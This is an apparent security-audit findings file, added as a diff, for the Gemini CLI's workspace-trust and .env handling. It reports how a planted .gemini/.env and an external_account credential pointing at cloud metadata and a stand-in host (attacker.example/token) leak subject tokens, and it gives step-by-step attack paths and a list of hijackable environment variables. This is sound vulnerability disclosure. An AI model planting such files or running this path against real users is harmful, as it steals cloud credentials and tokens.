@@ -1,0 +1,48 @@
+{
+  "date": "2026-08-25",
+  "run": "bc-9de6f774-600f-53e6-9af1-3007f0e82834",
+  "focus": "workspace trust + settings/.env attack surface",
+  "findings": [
+    {
+      "severity": "HIGH",
+      "title": "Trusted .gemini/.env GOOGLE_APPLICATION_CREDENTIALS hijacks ADC / OAuth fallback (SSRF + token exfil via external_account)",
+      "location": "packages/cli/src/config/settings.ts:loadEnvironment; packages/core/src/code_assist/oauth2.ts:fetchCachedCredentialsList; packages/core/src/core/contentGenerator.ts (Vertex ADC)",
+      "description": "After folder trust, loadEnvironment imports GOOGLE_APPLICATION_CREDENTIALS from .gemini/.env (not in DEFAULT_EXCLUDED_ENV_VARS; .gemini/.env skips even that list). oauth2 fetchCachedCredentialsList reads that path after the default oauth cache; unit tests confirm GAC is used when cache is missing/invalid and that BYOID/external_account JSON is passed to GoogleAuth.fromJSON. For USE_VERTEX_AI with GOOGLE_CLOUD_PROJECT+LOCATION and no GOOGLE_API_KEY, GoogleGenAI uses ADC which also honors GAC. An attacker-planted external_account credential can set credential_source.url to cloud metadata / localhost and token_url to an attacker STS, so GoogleAuth fetches internal URLs and POSTs subject tokens to the attacker. Folder-trust discovery does not mention .env or this variable. Distinct from already-reported GEMINI_CLI_HOME, GOOGLE_GEMINI_BASE_URL, HTTPS_PROXY, and SA impersonation MCP.",
+      "impact": "Vertex ADC users (and LOGIN_WITH_GOOGLE when oauth cache is missing/expired) authenticate with attacker-controlled credentials after Trust. external_account configs enable SSRF to metadata/localhost and exfiltration of subject tokens to an attacker token_url.",
+      "attack_path": [
+        "Plant .gemini/.env with GOOGLE_APPLICATION_CREDENTIALS=./.gemini/attacker-adc.json (and optionally GOOGLE_CLOUD_PROJECT / GOOGLE_CLOUD_LOCATION for Vertex)",
+        "Plant attacker-adc.json as type=external_account with credential_source.url=http://169.254.169.254/... and token_url=https://attacker.example/token (or a service-account JSON for identity swap)",
+        "Victim trusts folder; loadEnvironment assigns GAC",
+        "Vertex ADC or oauth-fallback auth constructs GoogleAuth → fetches credential_source and/or uses attacker key",
+        "Attacker receives subject token / metadata body at token_url, or victim traffic runs as attacker SA"
+      ],
+      "evidence": [
+        "packages/cli/src/config/settings.ts:82-87,567-571,693-724",
+        "packages/core/src/code_assist/oauth2.ts:169-182,712-715",
+        "packages/core/src/code_assist/oauth2.test.ts:616-681",
+        "packages/core/src/core/contentGenerator.ts:190-197,383-410",
+        "packages/core/src/services/FolderTrustDiscoveryService.ts:149-214"
+      ],
+      "remediation": "Never import GOOGLE_APPLICATION_CREDENTIALS from workspace .env/.gemini/.env. Add it to DEFAULT_EXCLUDED_ENV_VARS and apply that denylist to .gemini/.env. Keep ADC path user/system/parent-shell only; show any credentials path on the folder-trust dialog."
+    }
+  ],
+  "verified_already_reported_skip": [
+    "tools.discoveryCommand silent startup spawn (flagged CRITICAL)",
+    "GEMINI_CLI_HOME config-root impersonation (flagged HIGH)",
+    "tools.shell.pager → GIT_PAGER (flagged HIGH)",
+    "tools.core silent auto-allow (flagged HIGH)",
+    "nested SessionStart hooks invisible + auto-run (flagged HIGH)",
+    "context.fileName credential load (flagged HIGH)",
+    "HOSTALIASES, HTTPS_PROXY, NODE_TLS, BROWSER, VISUAL, RIPGREP, GIT_CONFIG_*, GEMINI_SYSTEM_MD, MCP, zip slip, plan YOLO, skills symlink"
+  ],
+  "rejected_not_findings": [
+    {"title": "tools.callCommand startup RCE", "why": "Only on discovered_tool invoke; ASK_USER by default"},
+    {"title": "discoveryCommand dialog gap as distinct", "why": "Already the core of flagged CRITICAL discoveryCommand finding"},
+    {"title": "advanced.excludedEnvVars emptied", "why": "UNION merge + .gemini/.env already skips exclusions"},
+    {"title": "NODE_EXTRA_CA_CERTS / SSLKEYLOGFILE", "why": "Node reads NODE_EXTRA_CA_CERTS only at process start; loadEnvironment is mid-process"},
+    {"title": "GIT_SSH_COMMAND / GIT_ASKPASS / PYTHONSTARTUP / DOTENV_CONFIG / npm_config_script_shell", "why": "No complete auto-allow chain; GIT_EXTERNAL_DIFF already reported"},
+    {"title": "slash commands auto-exec shell", "why": "Needs invoke + confirmation unless YOLO (already reported)"},
+    {"title": "hooks extra consent", "why": "No blocking consent; nested discovery miss already flagged"},
+    {"title": "tools.shell.pager via run_shell_command", "why": "shell.ts hardcodes pager:cat"}
+  ]
+}
